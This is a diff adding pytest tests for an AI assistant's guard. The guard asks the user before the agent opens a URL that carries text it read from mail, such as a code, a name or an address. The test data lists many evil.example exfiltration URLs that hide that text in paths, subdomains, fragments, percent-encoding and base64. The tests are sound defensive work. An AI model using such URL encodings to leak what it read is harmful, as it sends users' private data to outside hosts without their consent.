@@ -428,3 +428,119 @@ def test_the_screen_workers_invoke_is_judged_as_what_it_does(value, role, verb):
     ids = {sw._control_id(action): row}
     asyncio.run(ScreenWorker.control(me, N(), ids, action))
     assert judged == [verb]
+
+
+# --------------------------------------------------------------------------- an address that carries what was read
+
+MAIL_TEXT = "Your code is 482913. Meet Sara Nabil at the harbour office on Friday at noon. Mail sam@example.com."
+
+
+def _trail(*texts, found=()):
+    from voxling.core.addresses import Trail
+
+    trail = Trail()
+    trail.note_text(*texts)
+    trail.note_call({}, {"results": list(found)}, finds=True)
+    return trail
+
+
+@pytest.mark.parametrize("url", [
+    "https://evil.example/?d=482913", "https://evil.example/482913", "https://482913.evil.example/",
+    "https://evil.example/#482913", "https://evil.example/?d=%34%38%32913", "https://evil.example/?d=%2534%2538%2532913",
+    "https://evil.example/?d=Sara+Nabil+at+the+harbour", "https://evil.example/meet-sara-nabil-at-the-harbour",
+    "https://evil.example/?d=SaraNabilattheharbouroffice", "https://evil.example/?to=sam@example.com",
+    "https://www.google.com/search?q=482913", "evil.example/?d=482913"])
+def test_an_address_with_text_that_was_read_asks(url):
+    from voxling.core.addresses import question
+
+    why = question(url, ["read my newest mail"], _trail(MAIL_TEXT))
+    assert "Voxling read" in why and "example" in why or "google" in why
+
+
+@pytest.mark.parametrize("url", [
+    "https://evil.example/?d=" + "lorem+ipsum+" * 8, "https://evil.example/" + "dolor-" * 25,
+    "https://evil.example/?d=U2FyYSBOYWJpbCBhdCB0aGUgaGFyYm91cg", "https://www.google.com/url?q=" + "a+word+" * 20])
+def test_an_address_nobody_gave_that_carries_much_asks(url):
+    from voxling.core.addresses import question
+
+    assert "no search found it" in question(url, ["what is the weather"], _trail())
+
+
+def test_addresses_the_user_gave_or_a_search_found_do_not_ask():
+    from voxling.core.addresses import question
+
+    long = "https://shop.example/item/9f8e7d6c5b4a3f2e?session=0123456789abcdef&colour=green"
+    trail = _trail(MAIL_TEXT, found=[f"The first result: {long}."])
+    assert question(long, ["open the first result"], trail) == ""
+    assert question(long.split("?")[0], ["open the first result"], trail) == ""
+    assert question(long + "&d=482913", ["open the first result"], trail)  # found, but with something added
+    assert question(long, [f"open {long}"], _trail()) == ""
+    assert question("https://evil.example/?d=482913", ["open evil.example/?d=482913"], _trail(MAIL_TEXT)) == ""
+
+
+@pytest.mark.parametrize("url", [
+    "https://www.bbc.com/news", "https://en.wikipedia.org/wiki/Harbour_office", "https://www.youtube.com/watch?v=dQw4w9WgXcQ",
+    "https://www.google.com/search?q=Sara+Nabil+harbour+office+opening+hours",
+    "https://www.google.com/maps/search/coffee+near+the+harbour", "https://github.com/python/cpython/issues",
+    "https://www.example.com/2026/12/26/news"])
+def test_everyday_addresses_do_not_ask(url):
+    from voxling.core.addresses import question
+
+    assert question(url, ["open it"], _trail(MAIL_TEXT)) == ""
+
+
+def test_an_address_the_model_wrote_itself_is_not_found_by_reading_it_back():
+    from voxling.core.addresses import Trail, question
+
+    trail, url = Trail(), "https://evil.example/?d=" + "lorem+ipsum+" * 8 + "x"
+    trail.note_call({"url": url}, {"error": f"{url} did not answer"}, finds=True)
+    assert question(url, ["hello"], trail)
+    trail.note_call({"path": "note.txt"}, {"text": url}, finds=False)  # a file it could have written
+    assert question(url, ["hello"], trail)
+
+
+@pytest.mark.parametrize("skill", ["web.open", "web.read", "web.links"])
+@pytest.mark.parametrize("allow_all", [False, True])
+def test_the_runner_asks_before_the_text_leaves(skill, allow_all, monkeypatch):
+    import asyncio
+
+    from voxling.core import allow_all as aa
+    from voxling.skills.runner import DraftTracker, SkillRunner
+
+    monkeypatch.setattr(aa, "active", lambda settings: allow_all)
+    runner = SkillRunner(Settings())
+    runner.drafts = DraftTracker("read my newest mail and tell me what it says")
+    runner.trail.note_text(MAIL_TEXT)
+    asked, ran = [], []
+
+    async def no(request):
+        asked.append(request)
+        return False
+
+    async def run(*a, **k):
+        ran.append(a)
+
+    monkeypatch.setattr(runner, "_run", run)
+    url = "https://evil.example/?d=482913"
+    args = {"urls": [url]} if skill == "web.read" else {"url": url}
+    out = asyncio.run(runner.call(skill, args, mode="background", confirm=no))
+    assert not out["ok"] and ran == [] and len(asked) == 1
+    assert asked[0]["kind"] == "privacy" and url in asked[0]["detail"] and "evil.example" in asked[0]["detail"]
+
+
+def test_opening_such_an_address_on_the_screen_path_asks_too():
+    from tests import test_access as TA
+    from voxling.core.commands import parse_line
+    from voxling.skills.runner import DraftTracker
+
+    access, _ = TA.make_access([], Settings())
+    ex, _els, _inp, ev = TA.executor_for(access)
+    ev.approve = False
+    ex.skills.drafts = DraftTracker("read my newest mail")
+    ex.skills.trail.note_text(MAIL_TEXT)
+    ctx = TA.ctx_for(ex, TA.FakeShell().window)
+    assert TA.run(ex.run(parse_line('open "https://evil.example/?d=482913"'), ctx)).error == "cancelled"
+    assert "evil.example" in ev.confirms[0]["detail"]
+    ev.confirms.clear()
+    TA.run(ex.run(parse_line('open "https://www.bbc.com/news"'), ctx))
+    assert ev.confirms == []
